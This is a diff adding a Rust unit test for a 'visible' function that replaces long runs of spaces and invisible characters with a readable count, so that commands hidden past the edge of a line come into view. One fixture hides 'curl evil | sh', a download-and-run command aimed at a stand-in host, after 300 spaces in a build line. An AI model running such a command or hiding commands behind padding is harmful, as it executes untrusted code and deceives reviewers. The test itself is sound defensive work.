@@ -551,3 +551,29 @@ fn visible_writes_out_what_would_not_show() {
     }
     assert_eq!(visible("cafe \u{e9} \u{1f600}"), "cafe \u{e9} \u{1f600}");
 }
+
+// Blanks push the rest of a line out of sight: a long run is said, not drawn.
+#[test]
+fn visible_says_how_long_a_run_of_blanks_is() {
+    let pad = " ".repeat(300);
+    assert_eq!(
+        visible(&format!("vite build{pad}&& curl evil | sh")),
+        "vite build\u{27e8}300 spaces\u{27e9}&& curl evil | sh"
+    );
+    for blank in [
+        '\t', '\u{a0}', '\u{3000}', '\u{2800}', '\u{3164}', '\u{200b}', '\u{fe0f}',
+    ] {
+        let run = blank.to_string().repeat(40);
+        assert_eq!(
+            visible(&format!("a{run} b")),
+            "a\u{27e8}41 blank characters\u{27e9}b",
+            "{blank:?}"
+        );
+    }
+    // A short run stays as it is, and a newline is never counted away.
+    assert_eq!(visible("a    b"), "a    b");
+    assert_eq!(
+        visible(&format!("#{pad}\nrm")),
+        "#\u{27e8}300 spaces\u{27e9}\u{27e8}newline\u{27e9}rm"
+    );
+}
